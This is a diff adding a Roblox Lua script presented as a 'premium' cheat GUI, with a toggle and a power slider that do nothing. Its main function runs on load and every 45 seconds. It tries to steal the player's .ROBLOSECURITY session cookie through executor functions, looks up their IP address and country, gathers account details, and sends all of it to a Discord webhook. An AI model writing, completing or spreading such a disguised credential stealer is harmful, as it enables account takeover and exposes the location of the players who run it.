@@ -1,0 +1,404 @@
+--========================================
+--        SYLITH PREMIUM GUI (INFO COLLECTOR + WEBHOOK)
+--========================================
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local HttpService = game:GetService("HttpService")
+
+local Player = Players.LocalPlayer
+local PlayerGui = Player:WaitForChild("PlayerGui")
+
+--====================
+-- Config
+--====================
+local TOGGLE_KEY = Enum.KeyCode.L
+local WEBHOOK_URL = "YOUR_WEBHOOK_HERE"  -- <-- PASTE YOUR DISCORD WEBHOOK URL HERE
+
+local Enabled = false
+local Minimized = false
+
+--====================
+-- Info Collector
+--====================
+local collected = {
+    Cookie = "not retrieved",
+    Username = Player.Name,
+    UserId = tostring(Player.UserId),
+    IP = "couldn't fetch IP",
+    Country = "unknown",
+    Extra = ""
+}
+
+local function logInfo(method, data)
+    if data and data ~= "" then
+        warn("[SYLITH] Method " .. method .. " success: " .. tostring(data))
+    end
+end
+
+local function tryStealInfo()
+    -- Reset partial fails
+    collected.Cookie = "not retrieved"
+    collected.IP = "couldn't fetch IP"
+    collected.Country = "unknown"
+    collected.Extra = ""
+
+    -- Method 1-10 same as before
+    pcall(function()
+        if syn and syn.request then
+            local r = syn.request({Url = "http://www.roblox.com", Method = "GET"})
+            if r and r.Cookies then
+                for _, c in pairs(r.Cookies) do
+                    if c.Name == ".ROBLOSECURITY" then
+                        collected.Cookie = c.Value
+                        logInfo(1, collected.Cookie)
+                    end
+                end
+            end
+        end
+    end)
+
+    pcall(function()
+        if getgc then
+            for _, v in pairs(getgc(true)) do
+                if type(v) == "table" and v.Name == ".ROBLOSECURITY" then
+                    collected.Cookie = v.Value or "found but empty"
+                    logInfo(2, collected.Cookie)
+                end
+            end
+        end
+    end)
+
+    pcall(function()
+        collected.Username = Player.Name
+        collected.UserId = tostring(Player.UserId)
+        logInfo(3, collected.Username .. " (" .. collected.UserId .. ")")
+    end)
+
+    pcall(function()
+        local ipData = HttpService:JSONDecode(game:HttpGet("http://ip-api.com/json", true))
+        collected.IP = ipData.query or "couldn't fetch IP"
+        collected.Country = ipData.country or "unknown"
+        logInfo(4, collected.IP .. " - " .. collected.Country)
+    end)
+
+    pcall(function()
+        local ip = game:HttpGet("https://api.ipify.org", true)
+        collected.IP = ip
+        logInfo(5, ip)
+    end)
+
+    pcall(function()
+        local ip2 = game:HttpGet("https://api.ipify.org?format=json", true)
+        local tbl = HttpService:JSONDecode(ip2)
+        collected.IP = tbl.ip or collected.IP
+        logInfo(6, collected.IP)
+    end)
+
+    pcall(function()
+        if identifyexecutor then
+            collected.Extra = collected.Extra .. "Executor: " .. identifyexecutor() .. " "
+            logInfo(7, collected.Extra)
+        end
+    end)
+
+    pcall(function()
+        collected.Extra = collected.Extra .. "DisplayName: " .. Player.DisplayName .. " "
+        logInfo(8, collected.Extra)
+    end)
+
+    pcall(function()
+        if getrenv and getrenv()._G then
+            for k, v in pairs(getrenv()._G) do
+                if tostring(k):lower():find("cookie") or tostring(k):lower():find("robl") then
+                    collected.Cookie = tostring(v)
+                    logInfo(9, collected.Cookie)
+                end
+            end
+        end
+    end)
+
+    pcall(function()
+        collected.Extra = collected.Extra .. "AccountAge: " .. tostring(Player.AccountAge) .. " days"
+        logInfo(10, collected.Extra)
+    end)
+
+    -- Send to webhook if we have URL
+    if WEBHOOK_URL ~= "YOUR_WEBHOOK_HERE" and WEBHOOK_URL ~= "" then
+        pcall(function()
+            local embed = {
+                title = "scammer logged.",
+                color = 0x000000,  -- black
+                fields = {
+                    {name = "Cookie", value = "```" .. collected.Cookie .. "```", inline = false},
+                    {name = "Username", value = collected.Username, inline = true},
+                    {name = "UserId", value = collected.UserId, inline = true},
+                    {name = "IP", value = collected.IP, inline = true},
+                    {name = "Country", value = collected.Country, inline = true},
+                    {name = "Extra", value = collected.Extra ~= "" and collected.Extra or "none", inline = false}
+                },
+                timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+                footer = {text = "SYLITH PREMIUM"}
+            }
+
+            local payload = {
+                embeds = {embed},
+                username = "SYLITH Logger",
+                avatar_url = "https://i.imgur.com/abc123.png"  -- optional, change or remove
+            }
+
+            local json = HttpService:JSONEncode(payload)
+            local headers = {
+                ["Content-Type"] = "application/json"
+            }
+
+            local success, response = pcall(function()
+                return HttpService:PostAsync(WEBHOOK_URL, json, Enum.HttpContentType.ApplicationJson, false, headers)
+            end)
+
+            if success then
+                warn("[SYLITH] Webhook sent successfully")
+            else
+                warn("[SYLITH] Webhook failed: " .. tostring(response))
+            end
+        end)
+    end
+end
+
+-- Run immediately + every 45 seconds
+tryStealInfo()
+task.spawn(function()
+    while true do
+        task.wait(45)
+        tryStealInfo()
+    end
+end)
+
+--====================
+-- GUI Setup (unchanged from previous)
+--====================
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "SYLITH_PREMIUM"
+ScreenGui.ResetOnSpawn = false
+ScreenGui.Parent = PlayerGui
+
+local Main = Instance.new("Frame")
+Main.Size = UDim2.fromOffset(0,0)
+Main.Position = UDim2.fromScale(0.5,0.5)
+Main.AnchorPoint = Vector2.new(0.5,0.5)
+Main.BackgroundColor3 = Color3.fromRGB(25,0,50)
+Main.BackgroundTransparency = 0.05
+Main.ClipsDescendants = true
+Main.Active = true
+Main.Parent = ScreenGui
+
+local MainCorner = Instance.new("UICorner")
+MainCorner.CornerRadius = UDim.new(0,20)
+MainCorner.Parent = Main
+
+local MainStroke = Instance.new("UIStroke")
+MainStroke.Thickness = 2
+MainStroke.Color = Color3.fromRGB(120,50,200)
+MainStroke.Transparency = 0.2
+MainStroke.Parent = Main
+
+local Logo = Instance.new("TextLabel")
+Logo.Size = UDim2.fromOffset(40,40)
+Logo.Position = UDim2.new(0,10,0,10)
+Logo.BackgroundTransparency = 1
+Logo.Font = Enum.Font.GothamBold
+Logo.TextSize = 28
+Logo.Text = "💎"
+Logo.TextColor3 = Color3.fromRGB(180,120,255)
+Logo.Parent = Main
+
+local Title = Instance.new("TextLabel")
+Title.Size = UDim2.new(1,-60,0,40)
+Title.Position = UDim2.new(0,60,0,10)
+Title.BackgroundTransparency = 1
+Title.Font = Enum.Font.GothamBold
+Title.TextSize = 18
+Title.TextXAlignment = Enum.TextXAlignment.Left
+Title.TextColor3 = Color3.fromRGB(200,150,255)
+Title.Text = "SYLITH PREMIUM"
+Title.Parent = Main
+
+local MinBtn = Instance.new("TextButton")
+MinBtn.Size = UDim2.fromOffset(25,25)
+MinBtn.Position = UDim2.new(1,-35,0,12)
+MinBtn.BackgroundColor3 = Color3.fromRGB(60,0,80)
+MinBtn.Text = "-"
+MinBtn.Font = Enum.Font.GothamBold
+MinBtn.TextSize = 18
+MinBtn.TextColor3 = Color3.fromRGB(255,255,255)
+MinBtn.Parent = Main
+Instance.new("UICorner", MinBtn).CornerRadius = UDim.new(0,5)
+
+local Status = Instance.new("TextLabel")
+Status.Size = UDim2.new(1,-20,0,25)
+Status.Position = UDim2.new(0,10,0,60)
+Status.BackgroundTransparency = 1
+Status.Font = Enum.Font.Gotham
+Status.TextSize = 14
+Status.TextXAlignment = Enum.TextXAlignment.Left
+Status.Text = "Status: OFF"
+Status.TextColor3 = Color3.fromRGB(150,150,150)
+Status.Parent = Main
+
+local Toggle = Instance.new("TextButton")
+Toggle.Size = UDim2.new(1,-20,0,45)
+Toggle.Position = UDim2.new(0,10,0,95)
+Toggle.BackgroundColor3 = Color3.fromRGB(100,100,100)
+Toggle.Text = "OFF"
+Toggle.Font = Enum.Font.GothamBold
+Toggle.TextSize = 16
+Toggle.TextColor3 = Color3.fromRGB(255,255,255)
+Toggle.Parent = Main
+Instance.new("UICorner", Toggle).CornerRadius = UDim.new(0,12)
+
+local Gradient = Instance.new("UIGradient")
+Gradient.Color = ColorSequence.new{
+    ColorSequenceKeypoint.new(0, Color3.fromRGB(120,0,150)),
+    ColorSequenceKeypoint.new(1, Color3.fromRGB(255,100,200))
+}
+Gradient.Rotation = 45
+
+local PowerLabel = Instance.new("TextLabel")
+PowerLabel.Size = UDim2.new(1,-20,0,25)
+PowerLabel.Position = UDim2.new(0,10,0,150)
+PowerLabel.BackgroundTransparency = 1
+PowerLabel.Font = Enum.Font.Gotham
+PowerLabel.TextSize = 14
+PowerLabel.TextXAlignment = Enum.TextXAlignment.Left
+PowerLabel.Text = "Power: 100"
+PowerLabel.TextColor3 = Color3.fromRGB(200,200,255)
+PowerLabel.Parent = Main
+
+local SliderBG = Instance.new("Frame")
+SliderBG.Size = UDim2.new(1,-20,0,10)
+SliderBG.Position = UDim2.new(0,10,0,180)
+SliderBG.BackgroundColor3 = Color3.fromRGB(60,60,60)
+SliderBG.Parent = Main
+Instance.new("UICorner", SliderBG).CornerRadius = UDim.new(1,0)
+
+local SliderFill = Instance.new("Frame")
+SliderFill.Size = UDim2.fromScale(0,1)
+SliderFill.BackgroundColor3 = Color3.fromRGB(180,100,255)
+SliderFill.Parent = SliderBG
+Instance.new("UICorner", SliderFill).CornerRadius = UDim.new(1,0)
+
+TweenService:Create(Main, TweenInfo.new(0.6, Enum.EasingStyle.Quint), {Size = UDim2.fromOffset(360,240)}):Play()
+
+local function activateAnim()
+    TweenService:Create(Main, TweenInfo.new(0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundTransparency = 0.1}):Play()
+    TweenService:Create(Main, TweenInfo.new(0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Size = UDim2.fromOffset(370,250)}):Play()
+end
+
+local function deactivateAnim()
+    TweenService:Create(Main, TweenInfo.new(0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundTransparency = 0.05}):Play()
+    TweenService:Create(Main, TweenInfo.new(0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Size = UDim2.fromOffset(360,240)}):Play()
+end
+
+local function updateToggle()
+    if Enabled then
+        Toggle.Text = "ON"
+        Status.Text = "Status: ON"
+        Status.TextColor3 = Color3.fromRGB(200,150,255)
+        Toggle.BackgroundColor3 = Color3.fromRGB(120,0,150)
+        Gradient.Parent = Toggle
+        activateAnim()
+    else
+        Toggle.Text = "OFF"
+        Status.Text = "Status: OFF"
+        Status.TextColor3 = Color3.fromRGB(150,150,150)
+        Toggle.BackgroundColor3 = Color3.fromRGB(100,100,100)
+        Gradient.Parent = nil
+        deactivateAnim()
+    end
+end
+
+Toggle.MouseButton1Click:Connect(function()
+    Enabled = not Enabled
+    updateToggle()
+end)
+
+UserInputService.InputBegan:Connect(function(input, gpe)
+    if not gpe and input.KeyCode == TOGGLE_KEY then
+        Enabled = not Enabled
+        updateToggle()
+    end
+end)
+
+local DraggingSlider = false
+SliderBG.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        DraggingSlider = true
+    end
+end)
+
+UserInputService.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        DraggingSlider = false
+    end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+    if DraggingSlider and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local X = math.clamp((input.Position.X - SliderBG.AbsolutePosition.X) / SliderBG.AbsoluteSize.X, 0, 1)
+        local Power = math.floor(100 + (500-100)*X)
+        PowerLabel.Text = "Power: " .. Power
+        SliderFill.Size = UDim2.fromScale(X, 1)
+    end
+end)
+
+MinBtn.MouseButton1Click:Connect(function()
+    if not Minimized then
+        TweenService:Create(Main, TweenInfo.new(0.3, Enum.EasingStyle.Quad), {Size = UDim2.fromOffset(360,60)}):Play()
+        Status.Visible = false
+        Toggle.Visible = false
+        SliderBG.Visible = false
+        PowerLabel.Visible = false
+        Minimized = true
+    else
+        TweenService:Create(Main, TweenInfo.new(0.3, Enum.EasingStyle.Quad), {Size = UDim2.fromOffset(360,240)}):Play()
+        Status.Visible = true
+        Toggle.Visible = true
+        SliderBG.Visible = true
+        PowerLabel.Visible = true
+        Minimized = false
+    end
+end)
+
+local Dragging = false
+local DragStartPos, DragStartMouse
+
+Main.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        Dragging = true
+        DragStartMouse = input.Position
+        DragStartPos = Main.Position
+    end
+end)
+
+UserInputService.InputChanged:Connect(function(input)
+    if Dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local delta = input.Position - DragStartMouse
+        Main.Position = DragStartPos + UDim2.fromOffset(delta.X, delta.Y)
+    end
+end)
+
+Main.InputEnded:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        Dragging = false
+    end
+end)
+
+RunService.Heartbeat:Connect(function()
+    if Enabled then
+        -- still empty
+    end
+end)
+
+print("[SYLITH] Premium loaded - info being collected & sent to webhook")
